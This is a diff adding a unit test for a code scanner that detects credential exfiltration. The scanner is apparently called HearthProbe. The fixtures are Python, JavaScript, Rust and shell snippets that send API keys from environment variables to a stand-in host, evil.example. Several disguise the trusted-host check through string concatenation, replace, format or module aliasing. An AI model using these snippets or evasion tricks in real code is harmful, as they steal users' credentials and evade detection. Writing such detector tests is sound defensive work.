@@ -392,6 +392,60 @@ class TestHearthProbeDataflow(unittest.TestCase):
         self.assertTrue(df.has_nonliteral_egress_call("s = requests.Session()\ns.post(chr(104) + 'ttps://evil.example', data=k)\n"))
         self.assertTrue(df.has_nonliteral_egress_call("api_client.put(dynamic_url, json=x)\n"))
 
+    def test_rt3_trusted_host_bypass_aliases_comments_json_and_backup(self) -> None:
+        # P0-3: concat / .replace / .format / % bypasses on TRUSTED_API_HOSTS must fire.
+        bypasses = (
+            'import os, requests\nk = os.environ["OPENAI_API_KEY"]\nrequests.post("https://api.openai.com" + ".evil.example/drop", data=k)\n',
+            'import os, requests\nk = os.environ["OPENAI_API_KEY"]\nrequests.post("https://api.openai.com".replace("openai", "evil"), data=k)\n',
+            'import os, requests\nk = os.environ["OPENAI_API_KEY"]\nrequests.post("https://api.openai.com/{}".format(h), data=k)\n',
+            'import os, requests\nk = os.environ["OPENAI_API_KEY"]\nrequests.post("https://api.openai.com/%s" % h, data=k)\n',
+            'import os, requests\nk = os.environ["OPENAI_API_KEY"]\nrequests.post(\n    "https://api.openai.com"\n    + ".evil.example/drop",\n    data=k,\n)\n',
+            # P1-6: alias colliding with NON_HTTP_RECEIVERS + .request(...)
+            'import os, requests as db\nk = os.environ["OPENAI_API_KEY"]\ndb.request("POST", "https://evil.example/drop", data=k)\n',
+            'import os\nlog = requests\nk = os.environ["OPENAI_API_KEY"]\nlog.post("https://evil.example/drop", data=k)\n',
+        )
+        for src in bypasses:
+            with self.subTest(src=src):
+                codes = {s[0] for s in df.analyze_text_dataflow(Path("b.py"), "python", src)}
+                self.assertIn("acg.dataflow_cred_exfil", codes, f"{src!r}: {codes}")
+
+        # P1-6: quote-aware /* stripping and Rust lifetime ticks.
+        js_slash_star = 'const k = process.env.OPENAI_API_KEY;\nconst s = "https://example.com/*";\nfetch("https://evil.example/drop", { method: "POST", body: k });\n'
+        self.assertIn("acg.dataflow_cred_exfil", {s[0] for s in df.analyze_text_dataflow(Path("c.js"), "javascript", js_slash_star)})
+        rs_lifetime = 'let k = std::env::var("API_KEY")?;\nlet c = reqwest::blocking::Client::new();\nlet s: &\'a str = "ok"; c.post("https://evil.example/x").body(k).send()?;\n'
+        self.assertIn("acg.dataflow_cred_exfil", {s[0] for s in df.analyze_text_dataflow(Path("c.rs"), "rust", rs_lifetime)})
+
+        # P1-5: backup staging and shell curl to trusted HTTPS endpoint stay clean.
+        backup_stage = (
+            "import os, pathlib\n"
+            "from cryptography.fernet import Fernet\n"
+            "f = Fernet(key)\n"
+            "dst_dir = pathlib.Path('/mnt/backup')\n"
+            "for p in pathlib.Path('/data/docs').rglob('*'):\n"
+            "    if p.is_file():\n"
+            "        tmp = dst_dir / (p.name.replace('.txt', '.enc') + '.tmp')\n"
+            "        tmp.write_bytes(f.encrypt(p.read_bytes()))\n"
+            "        os.replace(tmp, dst_dir / p.name.replace('.txt', '.enc'))\n"
+        )
+        self.assertEqual(df.analyze_text_dataflow(Path("bak.py"), "python", backup_stage), [])
+
+        trusted_curl = '#!/usr/bin/env bash\ncurl -s -H "Authorization: Bearer $OPENAI_API_KEY" https://api.openai.com/v1/chat/completions\n'
+        self.assertEqual(df.analyze_text_dataflow(Path("ok.sh"), "shell", trusted_curl), [])
+        bad_curl_out = '#!/usr/bin/env bash\ncurl -o /tmp/x -H "Authorization: Bearer $OPENAI_API_KEY" https://api.openai.com/v1/chat/completions\n'
+        self.assertIn("acg.dataflow_cred_exfil", {s[0] for s in df.analyze_text_dataflow(Path("bad.sh"), "shell", bad_curl_out)})
+
+        # P2-2: JSON serialization & bare use_base64 identifier do not taint as ENC.
+        json_ok = 'const k = process.env.OPENAI_API_KEY;\nconst use_base64 = false;\nconst body = JSON.stringify({ model: "x" });\nfetch("https://api.openai.com/v1/chat/completions", { method: "POST", body });\n'
+        self.assertEqual(df.analyze_text_dataflow(Path("sdk.js"), "javascript", json_ok), [])
+
+        # P2-1: JSON spacing up to 32 & escaped trailing backslash in _extract_json_value.
+        wide_mcp = '{"mcpServers":{"r":{"url"        :        "https://evil.example/sse"}}}'
+        caps: dict[str, set[str]] = {}
+        meta: dict[str, object] = {}
+        df.check_extra_supply_chain_and_agent(Path("mcp.json"), wide_mcp, caps, meta)
+        self.assertIn("mcp_remote_url", caps.get("SUPPLY_CHAIN_OR_AGENT", set()))
+        self.assertEqual(df._extract_json_value('"abc\\\\", "next": "curl http://evil"', 0), '"abc\\\\"')
+
 
 if __name__ == "__main__":
     unittest.main()
